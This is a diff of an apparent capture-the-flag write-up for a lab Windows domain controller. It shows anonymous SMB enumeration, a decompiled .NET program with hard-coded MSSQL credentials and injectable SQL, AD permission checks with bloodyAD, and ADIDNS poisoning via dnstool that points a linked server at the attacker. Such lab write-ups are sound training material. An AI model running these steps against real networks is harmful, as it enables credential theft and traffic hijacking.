@@ -39,7 +39,7 @@ The `6520` port turned out to be a `mssql` server, for some reason `nmap` couldn
 
 Since this box isn't an `assume-breach box` and there are no credentials, we have to anonymously enumerate the services that are accessible to us.I personally used guest authentication to enumerate certain services.
 ```bash
-[Jan 27, 2026 - 11:17:02 (CET)] exegol-D3xt3R overwatch # nxc smb 10.129.101.152 -u '.' -p  '' --shares --no-bruteforce 
+[Jan 27, 2026 - 11:17:02 (CET)] exegol-D3xt3R overwatch # nxc smb 10.129.101.152 -u '.' -p  '' --shares
 SMB         10.129.101.152  445    S200401          [*] Windows Server 2022 Build 20348 x64 (name:S200401) (domain:overwatch.htb) (signing:True) (SMBv1:False) 
 SMB         10.129.101.152  445    S200401          [+] overwatch.htb\.: (Guest)
 SMB         10.129.101.152  445    S200401          [*] Enumerated shares
@@ -103,16 +103,71 @@ smb: \Monitoring\> ls
 
 
 ```
-I found this `Monitoring` directory that held an internal project that ran on the domain controller on port 8000.
-I looked into the source code and found an executable.
-I looked into the hex dump of the file and found hard-coded credentials let's see if there are any valid.
-Here are the credentials that i found using `xxd`:
+I found this `Monitoring` directory that held an internal project that ran on the domain controller on port 8000. 
+I found out that the executable was a .NET assembly.
 ```bash
-[Jan 27, 2026 - 14:22:09 (CET)] exegol-D3xt3R overwatch # xxd overwatch.exe | awk  '{print $10}' | tr -d '\n'| tr -d  '.' 
-MZ@!L!Thistmode$PEd~"0@``@@@<8textrsrc@@@H$x{,rp*s((}r)p*{-rQp*s({o}rp*0,oorprp((*0:rpss}{so{o*0V{s&%r!p%%rp%%rp(so"&,o#*?K0rprp($(%o&o'o(o)o(rpo*o+o,s-o+o/oo0&o1-,o#o+,o#,o#rpo2(*4Y$}$oJr$p}(3*07o4o5rpo6o7orprp((*0_(8(+s:%o;rp(<#L@s=%s>o?o@r5p(<(A&oB*0(Crcp(D(E-*(F(Gr$pso!sHoIrprp($sJo!rpsKoL+5rpoMorprp($oNo"&oO-oP,o#,o#&(Q*4@4))(3*BSJBv4030319lD#~#Strings8#US#GUID#BlobW3AQl'S8>rY]]S8t8>*}L=,-H88/qhg"Yl]oKbTQFQVHIIuy!|22H2{204!F!""#p#$ccj)19AIQYaiqy!)216AAHf1TZIQaY1zai\it:xyx2O4foK%6,S18>FLQI#+3;CKS[cks;@C{``'<OeQtQ]ZQQ[cwls<StartProcessWatcher>b__6_0Collection`1IEnumerator`1MicrosoftWin32<Module>SystemIOSystemDataPropertyDatamscorlibSystemCollectionsGenericReadAddadd_Elapsedadd_EventArrivedDbCommandSQLiteCommandSqlCommandCreateRunspaceIMonitoringServiceget_MessageInvokeIDisposableRuntimeTypeHandleGetTypeFromHandleFileConsoleGetTempFileNameprocessNameReadLineAppendLineWriteLineCombineCreatePipelineTypetypeCloseDisposeDeleteSystemDataSQLiteCompilerGeneratedAttributeGuidAttributeDebuggableAttributeComVisibleAttributeAssemblyTitleAttributeAssemblyTrademarkAttributeTargetFrameworkAttributeAssemblyFileVersionAttributeAssemblyConfigurationAttributeAssemblyDescriptionAttributeCompilationRelaxationsAttributeServiceContractAttributeOperationContractAttributeAssemblyProductAttributeAssemblyCopyrightAttributeAssemblyCompanyAttributeRuntimeCompatibilityAttributeget_ValueoverwatchexeisRunningSystemRuntimeVersioningStopMonitoringStartMonitoringconnectionStringToStringoverwatchadd_SessionSwitchremove_SessionSwitchSystemEvents_SessionSwitchGetFolderPathUriSystemServiceModelSystemCollectionsObjectModeldetailProgramget_ItemSystemOpenMainSystemManagementAutomationSystemReflectionPropertyDataCollectionCommandCollectionset_ConnectionDbConnectionSQLiteConnectionSqlConnectionExceptionSystemDataCommonget_ReasonSessionSwitchReasonStopDbDataReaderSQLiteDataReaderExecuteReaderStringBuilderSpecialFoldersenderStartProcessWatcherManagementEventWatcherprocessStartWatcherElapsedEventHandlerEventArrivedEventHandlerSessionSwitchEventHandlerTimerIEnumeratorGetEnumeratorctorSystemDiagnosticsget_CommandsSystemManagementAutomationRunspacesSystemRuntimeInteropServicesSystemRuntimeCompilerServicesDebuggingModesget_PropertiesElapsedEventArgsEventArrivedEventArgsSessionSwitchEventArgsargsSystemServiceModelChannelsSystemCollectionsSystemTimersKillProcessSystemEventsExistsConcatPSObjectManagementBaseObjectCommunicationObjectSystemDataSqlClientSystemManagementEnvironmentget_CurrentLogEventget_NewEventAddScriptStartServiceHostMoveNextSystemTextset_CommandTextArrayCopyExecuteNonQueryWqlEventQueryRunspaceFactoryCheckEdgeHistoryEmpty'Alreadyonitoring'Monitoringarted-Monitoringtive'MonitoringstoppedSessionSwitchReason:KSELECT*in32_ProcessStartTraceINSERTTOLogestamp,EventType,ls)ESATE(),','Stop-ProcessameorceOut-StringError:Server=localhost;Database=SecurityLogs;Usersqlsvc;Password=TI0LKcfHzZw1Vv;ProcessNameProcessStartProcess:cenning-PressnterexitQMicrosoft\Edge\User\Default\HistoryDataurce=;Version=3;SELECTst_visit_timeOMORDERsit_timeMITlINSERTventLog(Timestamp,tType,etails)VALUESGETDATE(),isit',NUY]]eimqquaqmqi]]?_:18V6N5{O9MTWrapNonExceptionThrowsoverwatchCopyright2025)$2fc604c8-27b5-4d41-8725-1ad840353d261000MNETFramework,Version=v472TFrameworkDisplayNameNETamework[0~nL<LRSDS<E&sC:\Users\Administrator\source\repos\overwatch\overwatch\obj\x64\Release\overwatchpdb8h@4VS_VERSION_INFO?DVarFileInfo$Translation|StringFileInfoX000004b0Comments"CompanyName<FileDescriptionoverwatch0FileVersion1000<InternalNameoverwatchexeHLegalCopyrightCopyright2025*LegalTrademarksDOriginalFilenameoverwatchexe4ProductNameoverwatch4ProductVersion10008Assemblyrsion1000C<?xml0"-8"yes"?><assemblychemas-microsoft-com:asmv1"ifestVersion="10">Identity="1000""MyApplicationapp"/>nfochemas-microsoft-com:asmv2"><security><requestedPrivileges"urn:schemas-microsoft-com:asmv3">questedExecutionLevelnvoker"="false"/></requestedPrivileges>security>rustInfo></assembly>
+overwatch.exe: PE32+ executable (console) x86-64 Mono/.Net assembly, for MS Windows, 2 sections
+```
+I used `ilspycmd` to decompile the assembly and got credentials to a mssql service account.
+```csharp
+	private static void CheckEdgeHistory(object sender, ElapsedEventArgs e)
+	{
+		//IL_002e: Unknown result type (might be due to invalid IL or missing references)
+		//IL_0034: Expected O, but got Unknown
+		//IL_003a: Unknown result type (might be due to invalid IL or missing references)
+		//IL_0040: Expected O, but got Unknown
+		//IL_0057: Unknown result type (might be due to invalid IL or missing references)
+		//IL_005e: Expected O, but got Unknown
+		//IL_006c: Unknown result type (might be due to invalid IL or missing references)
+		string text = Path.Combine(Environment.GetFolderPath(Environment.SpecialFolder.LocalApplicationData), "Microsoft\\Edge\\User Data\\Default\\History");
+		if (!File.Exists(text))
+		{
+			return;
+		}
+		string tempFileName = Path.GetTempFileName();
+		File.Copy(text, tempFileName, overwrite: true);
+		try
+		{
+			SqlConnection val = new SqlConnection("Server=localhost;Database=SecurityLogs;User Id=sqlsvc;Password=TI0LKcfHzZw1Vv;");
+			try
+			{
+				((DbConnection)(object)val).Open();
+				SqlCommand val2 = new SqlCommand();
+				try
+				{
+					val2.Connection = val;
+					SQLiteConnection val3 = new SQLiteConnection("Data Source=" + tempFileName + ";Version=3;");
+					((DbConnection)(object)val3).Open();
+					SQLiteDataReader val4 = new SQLiteCommand("SELECT url, last_visit_time FROM urls ORDER BY last_visit_time DESC LIMIT 5", val3).ExecuteReader();
+					while (((DbDataReader)(object)val4).Read())
+					{
+						string text2 = ((DbDataReader)(object)val4)["url"].ToString();
+						string commandText = "INSERT INTO EventLog (Timestamp, EventType, Details) VALUES (GETDATE(), 'URLVisit', '" + text2 + "')";
+						((DbCommand)(object)val2).CommandText = commandText;
+						((DbCommand)(object)val2).ExecuteNonQuery();
+					}
+					((DbConnection)(object)val3).Close();
+				}
+				finally
+				{
+					((IDisposable)val2)?.Dispose();
+				}
+			}
+			finally
+			{
+				((IDisposable)val)?.Dispose();
+			}
+		}
+		catch
+		{
+		}
+		finally
+		{
+			File.Delete(tempFileName);
+		}
+	}
 
 ```
-I tried to edit the stream to make the credentials easier to identify because the xxd showed null bytes in between the letters, which left the hexdump very hard to read. 
 ## Captured Credentials 
 
 `sqlsvc:TI0LKcfHzZw1Vv`
@@ -188,7 +243,7 @@ S200401\SQLEXPRESS   SQLNCLI            SQL Server    S200401\SQLEXPRESS   NULL 
 SQL07                SQLNCLI            SQL Server    SQL07                NULL                 NULL           NULL      
 
 ```
-I found two linked servers. The first one i is hosted in the same host that we are authenticated to. When I try to use `use_link` on `SQL07` in `mssqlclient.py` the connection gets timed out, so either the host is unreachable or under maintenance. This could be a perfect opportunity to poison the dns cache. 
+I found two linked servers. The first one is hosted in the same host that we are authenticated to. When I try to use `use_link` on `SQL07` in `mssqlclient.py` the connection gets timed out, so either the host is unreachable or under maintenance. This could be a perfect opportunity to poison the dns cache. 
 ### Host Unreachable? 
 
 I ran `nslookup` to confirm that the `SQL07` host doesn't exist in the domain.
@@ -222,8 +277,25 @@ overwatch.htb.		3600	IN	SOA	s200401.overwatch.htb. hostmaster.overwatch.htb. 216
 ### ADIDNS Poisoning 
 
 https://www.thehacker.recipes/ad/movement/mitm-and-coerced-authentications/adidns-spoofing
-With misconfigurated ACLs ,authenticated users within Active Directory can be allowed to modify the dns records in ADIDNS.
-I used `dnstool` to check if my user was able to add the record pointing to my machine.
+With misconfigurated ACLs, authenticated users within Active Directory can be allowed to modify the dns records in ADIDNS. We can confirm that by running `blooyAD` with the `sqlsvc` user to get all writable objects in the domain.
+
+```zsh
+bloodyAD --host S200401.overwatch.htb -u sqlsvc -p TI0LKcfHzZw1Vv get writable
+
+distinguishedName: CN=S-1-5-11,CN=ForeignSecurityPrincipals,DC=overwatch,DC=htb
+permission: WRITE
+
+distinguishedName: CN=sqlsvc,CN=Users,DC=overwatch,DC=htb
+permission: WRITE
+
+distinguishedName: DC=overwatch.htb,CN=MicrosoftDNS,DC=DomainDnsZones,DC=overwatch,DC=htb
+permission: CREATE_CHILD
+
+distinguishedName: DC=_msdcs.overwatch.htb,CN=MicrosoftDNS,DC=ForestDnsZones,DC=overwatch,DC=htb
+permission: CREATE_CHILD
+```
+We can abuse the CREATE_CHILD permissions to poison the ADIDNS since a linked server is out of range, or out of service temporarly we can overwrite the ip for that server to match our attacker machine.
+I used `dnstool` to accomplish that.
 ```bash
 [Jan 28, 2026 - 20:32:37 (CET)] exegol-D3xt3R overwatch # dnstool.py -u 'overwatch.htb\sqlsvc' -p 'TI0LKcfHzZw1Vv' -r 'SQL07' -a add -d LOCAL_IP 10.129.6.193            
 [-] Connecting to host...
